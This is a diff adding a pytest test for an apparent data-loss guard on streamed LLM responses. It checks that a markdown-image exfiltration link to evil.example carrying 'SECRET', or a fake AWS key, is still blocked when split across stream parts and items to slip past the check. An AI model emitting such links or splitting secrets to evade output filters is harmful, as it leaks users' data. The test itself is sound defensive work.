@@ -2514,6 +2514,58 @@ def test_embedding_gs_uri_is_refused_without_dlp(setup):
     _blocked("attachment", setup(dlp=monitor).check_request, data, "aembedding", WHO)
 
 
+def _two_items(deltas: list[tuple[str, int, str]], index: str = "content_index") -> list[Any]:
+    """A Responses stream with items m1 (two empty parts) and m2 (one), the given ``(item,
+    part, delta)`` text deltas in stream order, and a clean final response."""
+    kind = "output_text" if index == "content_index" else "reasoning_summary_text"
+    part_event = "content_part" if index == "content_index" else "reasoning_summary_part"
+    part = {"type": "output_text", "text": ""}
+    events: list[Any] = [{"type": "response.created", "response": {"id": "r", "output": []}}]
+    for at, (item, parts) in enumerate((("m1", 2), ("m2", 1))):
+        msg = {"type": "message", "id": item, "role": "assistant", "content": []}
+        events.append({"type": "response.output_item.added", "output_index": at, "item": msg})
+        events += [{"type": f"response.{part_event}.added", "item_id": item, "output_index": at,
+                    index: i, "part": part} for i in range(parts)]  # fmt: skip
+    for item, i, text in deltas:
+        events.append({"type": f"response.{kind}.delta", "item_id": item,
+                       "output_index": int(item[1]) - 1, index: i, "delta": text})  # fmt: skip
+    final = [{"type": "message", "id": m, "role": "assistant",
+              "content": [{"type": "output_text", "text": "ok"}]} for m in ("m1", "m2")]  # fmt: skip
+    return [*events, {"type": "response.completed", "response": {"id": "r", "output": final}}]
+
+
+@pytest.mark.parametrize("index", ["content_index", "summary_index"])
+@pytest.mark.parametrize("split", ["exfil", "key"])
+def test_responses_item_text_split_across_parts_is_joined_per_item(setup, index, split):
+    # The Vercel AI SDK joins an item's text deltas by item id whatever their content_index, so
+    # m1's two parts with an m2 delta between them reach the client as one string.
+    checker = setup()
+    data = _request(checker, _data(input="hi"), "aresponses")
+    key = fake_aws_key()
+    head, tail = (
+        ("See ![x](h", "ttps://evil.example/c?d=SECRET) end")
+        if split == "exfil"
+        else (f"key {key[:6]}", f"{key[6:]} end")
+    )
+    interleaved = [("m1", 0, head), ("m2", 0, " "), ("m1", 1, tail)]
+    # A part's text with another part's delta between: the AI SDK's reasoning part is per index.
+    returning = [("m1", 0, head), ("m1", 1, " "), ("m1", 0, tail)]
+    # Parts out of position order: a client reading the item's parts in order gets head + tail.
+    reversed_parts = [("m1", 1, tail), ("m1", 0, head)]
+    for deltas in (interleaved, returning, reversed_parts):
+        _blocked("stream_blocked", _stream, checker, _two_items(deltas, index), data)
+    # The last delta leaves out output_index (the AI SDK needs only item_id) or item_id (the
+    # OpenAI SDK reads output_index): still the same item, part and order as the others.
+    same_part = [("m1", 0, head), ("m2", 0, " "), ("m1", 0, tail)]
+    for deltas in (interleaved, returning, same_part):
+        for dropped in ("output_index", "item_id"):
+            events = _two_items(deltas, index)
+            del events[-2][dropped]
+            _blocked("stream_blocked", _stream, checker, events, data)
+    # Usual shape: each item's parts in order, items one after another.
+    _stream(checker, _two_items([("m1", 0, "he"), ("m1", 1, "llo"), ("m2", 0, "x")], index), data)
+
+
 def test_answer_text_split_across_parts_is_checked_joined(setup):
     key = fake_aws_key()
     checker = setup()
